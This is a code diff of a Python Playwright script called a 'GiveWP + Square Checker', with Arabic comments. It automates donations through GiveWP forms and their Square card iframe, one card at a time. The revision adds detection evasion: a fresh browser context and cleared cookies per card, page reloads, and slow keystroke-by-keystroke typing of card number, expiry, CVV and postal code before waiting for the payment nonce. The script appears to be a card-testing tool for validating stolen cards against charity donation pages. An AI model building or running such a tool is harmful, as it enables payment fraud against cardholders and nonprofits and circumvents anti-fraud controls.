@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — GiveWP + Square Checker (multi-card, paste, postal)
+#  main.py — GiveWP + Square Checker (fresh context per card)
 # ============================================================
 
 import asyncio
@@ -76,6 +76,7 @@ class GiveWPSquareChecker:
                 browser = await pw.chromium.launch(**launch_kwargs)
 
             try:
+                # context جديد لكل كارت - مفيش cache ولا cookies
                 ctx = await browser.new_context(
                     user_agent=self.ua,
                     viewport={"width": 540, "height": 1170},
@@ -152,12 +153,27 @@ class GiveWPSquareChecker:
 
                 page.on("request", on_request)
                 page.on("response", on_response)
-                await page.route("**/givewp-route=donate*", intercept_donate)
+                await ctx.route("**/*givewp-route=donate*", intercept_donate)
 
-                self._log(f"navigating → {self.target_url}")
+                # ============================================
+                # FRESH LOAD: كل كارت بيبدأ من صفحة جديدة
+                # ============================================
+                self._log(f"navigating → {self.target_url} (fresh)")
+                
+                # امسح الكوكيز والكاش
+                await ctx.clear_cookies()
+                
+                # افتح الصفحة
                 await page.goto(self.target_url,
                                 wait_until="domcontentloaded",
                                 timeout=self.timeout * 1000)
+                
+                # انتظر تحميل كامل
+                await page.wait_for_timeout(5000)
+                
+                # reload عشان نضمن إن كل حاجة fresh
+                self._log("reloading page for fresh state")
+                await page.reload(wait_until="domcontentloaded", timeout=self.timeout * 1000)
                 await page.wait_for_timeout(5000)
 
                 # find GiveWP iframe
@@ -184,9 +200,55 @@ class GiveWPSquareChecker:
 
                 self._log(f"GiveWP iframe: {give_frame.url[:100]}")
 
-                # STEP 0: amount
-                self._log("=== STEP 0: amount ===")
+                # ============================================
+                # STEP 0: click One Time + amount
+                # ============================================
+                self._log("=== STEP 0: One Time + amount ===")
 
+                # اضغط على "One Time" في الواجهة
+                one_time_clicked = False
+                for sel in [
+                    'button:has-text("One Time")',
+                    'label:has-text("One Time")',
+                    'div[role="radio"]:has-text("One Time")',
+                    'span:has-text("One Time")',
+                    'li:has-text("One Time")',
+                    '[data-value="one-time"]',
+                    'input[value="one-time"]',
+                ]:
+                    try:
+                        loc = give_frame.locator(sel).first
+                        if await loc.count() > 0:
+                            await loc.click(timeout=5000)
+                            one_time_clicked = True
+                            self._log(f"One Time clicked via {sel}")
+                            break
+                    except Exception:
+                        continue
+
+                if not one_time_clicked:
+                    self._log("One Time button not found, trying JS")
+                    try:
+                        await give_frame.evaluate("""
+                            () => {
+                                const all = document.querySelectorAll('*');
+                                for (const el of all) {
+                                    const txt = (el.innerText || '').trim();
+                                    if (txt === 'One Time' && el.children.length === 0) {
+                                        el.click();
+                                        return true;
+                                    }
+                                }
+                                return false;
+                            }
+                        """)
+                        self._log("One Time clicked via JS")
+                    except Exception as e:
+                        self._log(f"JS error: {e}")
+
+                await give_frame.wait_for_timeout(1500)
+
+                # املأ amount
                 for sel in ['input#amount-custom', 'input[placeholder*="amount" i]']:
                     try:
                         loc = give_frame.locator(sel).first
@@ -205,6 +267,7 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(1500)
 
+                # click Donate now
                 self._log("clicking Donate now → step 1")
                 for sel in [
                     'button[type="submit"]:has-text("Donate now")',
@@ -241,7 +304,9 @@ class GiveWPSquareChecker:
                     except Exception:
                         pass
 
+                # ============================================
                 # STEP 1: personal info
+                # ============================================
                 self._log("=== STEP 1: personal info ===")
 
                 for sel, val, label in [
@@ -254,6 +319,7 @@ class GiveWPSquareChecker:
                         if await loc.count() > 0:
                             await loc.click()
                             await give_frame.wait_for_timeout(100)
+                            await loc.fill("")
                             await loc.type(val, delay=30)
                             self._log(f"{label} filled")
                     except Exception as e:
@@ -299,7 +365,9 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(2000)
 
+                # ============================================
                 # STEP 2: address
+                # ============================================
                 self._log("=== STEP 2: address ===")
 
                 try:
@@ -327,13 +395,23 @@ class GiveWPSquareChecker:
                     except Exception:
                         pass
 
-                try:
-                    state_sel = give_frame.locator('select[autocomplete="address-level1"]').first
-                    if await state_sel.count() > 0:
-                        await state_sel.select_option(state, timeout=5000)
-                        self._log(f"state = {state}")
-                except Exception:
-                    pass
+                # state
+                state_set = False
+                for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
+                    try:
+                        state_sel = give_frame.locator(sel).first
+                        if await state_sel.count() > 0:
+                            await state_sel.select_option(state, timeout=5000)
+                            await give_frame.wait_for_timeout(500)
+                            val = await state_sel.input_value()
+                            self._log(f"state = {val}")
+                            state_set = True
+                            break
+                    except Exception:
+                        continue
+
+                if not state_set:
+                    self._log("WARNING: state not set")
 
                 await give_frame.wait_for_timeout(1000)
 
@@ -345,7 +423,9 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(3000)
 
+                # ============================================
                 # card iframe
+                # ============================================
                 self._log("=== card iframe ===")
 
                 card_frame = None
@@ -364,35 +444,37 @@ class GiveWPSquareChecker:
 
                 self._log(f"card iframe found")
 
-                # fill card using paste (insert_text)
-                async def try_fill(selectors, value, label):
-                    for sel in selectors:
+                # fill card using keyboard.type (natural keystrokes)
+                async def type_card(selector, value, label):
+                    for sel in ([selector] if isinstance(selector, str) else selector):
                         try:
                             loc = card_frame.locator(sel).first
                             if await loc.count() > 0:
                                 await loc.click()
-                                await card_frame.wait_for_timeout(200)
-                                await loc.fill("")
-                                await card_frame.wait_for_timeout(100)
-                                await page.keyboard.insert_text(value)
                                 await card_frame.wait_for_timeout(300)
-                                await loc.blur()
-                                await card_frame.wait_for_timeout(500)
-                                self._log(f"{label} filled (paste)")
+                                # امسح
+                                await page.keyboard.press("Control+A")
+                                await page.keyboard.press("Delete")
+                                await card_frame.wait_for_timeout(200)
+                                # اكتب حرف حرف
+                                await page.keyboard.type(value, delay=100)
+                                await card_frame.wait_for_timeout(300)
+                                await page.keyboard.press("Tab")
+                                await card_frame.wait_for_timeout(800)
+                                self._log(f"{label} typed")
                                 return True
                         except Exception:
                             continue
                     return False
 
-                await try_fill(['#cardNumber', 'input[name="cardNumber"]'], card_number, "card")
-                await try_fill(['#expirationDate', 'input[name="expirationDate"]'], exp_str, "expiry")
-                await try_fill(['#cvv', 'input[name="cvv"]'], cvv, "cvv")
+                await type_card(['#cardNumber', 'input[name="cardNumber"]'], card_number, "card")
+                await type_card(['#expirationDate', 'input[name="expirationDate"]'], exp_str, "expiry")
+                await type_card(['#cvv', 'input[name="cvv"]'], cvv, "cvv")
 
-                # wait for postal code to appear (after CVV)
+                # postal (لو ظهر)
                 await card_frame.wait_for_timeout(1000)
-
                 postal_filled = False
-                postal_selectors = [
+                for sel in [
                     '#postalCode',
                     'input[name="postalCode"]',
                     'input[name="postal_code"]',
@@ -401,32 +483,30 @@ class GiveWPSquareChecker:
                     'input[placeholder*="zip" i]',
                     'input[id*="postal" i]',
                     'input[id*="zip" i]',
-                ]
-                for sel in postal_selectors:
+                ]:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0:
                             if await loc.is_visible():
                                 await loc.click()
-                                await card_frame.wait_for_timeout(200)
-                                await page.keyboard.insert_text(zip_code)
                                 await card_frame.wait_for_timeout(300)
-                                await loc.blur()
-                                self._log(f"postal filled = {zip_code}")
+                                await page.keyboard.type(zip_code, delay=100)
+                                await card_frame.wait_for_timeout(300)
+                                await page.keyboard.press("Tab")
+                                await card_frame.wait_for_timeout(500)
+                                self._log(f"postal typed = {zip_code}")
                                 postal_filled = True
                                 break
                     except Exception:
                         continue
 
                 if not postal_filled:
-                    self._log("postal code not found (may not be required)")
+                    self._log("postal not found (may not be required)")
 
-                await card_frame.wait_for_timeout(1000)
-
-                # wait for nonce (max 15s)
+                # انتظر nonce (max 20s)
                 self._log("waiting for nonce...")
                 nonce_found = False
-                for i in range(15):
+                for i in range(20):
                     await give_frame.wait_for_timeout(1000)
                     if captured["nonce"]:
                         self._log(f"nonce captured: {captured['nonce'][:40]}...")
@@ -453,8 +533,7 @@ class GiveWPSquareChecker:
                         pass
 
                 if not nonce_found:
-                    self._log("no nonce after 15s")
-                    # continue anyway — maybe form submits without nonce in hidden input
+                    self._log("WARNING: no nonce after 20s")
 
                 await give_frame.wait_for_timeout(1000)
 
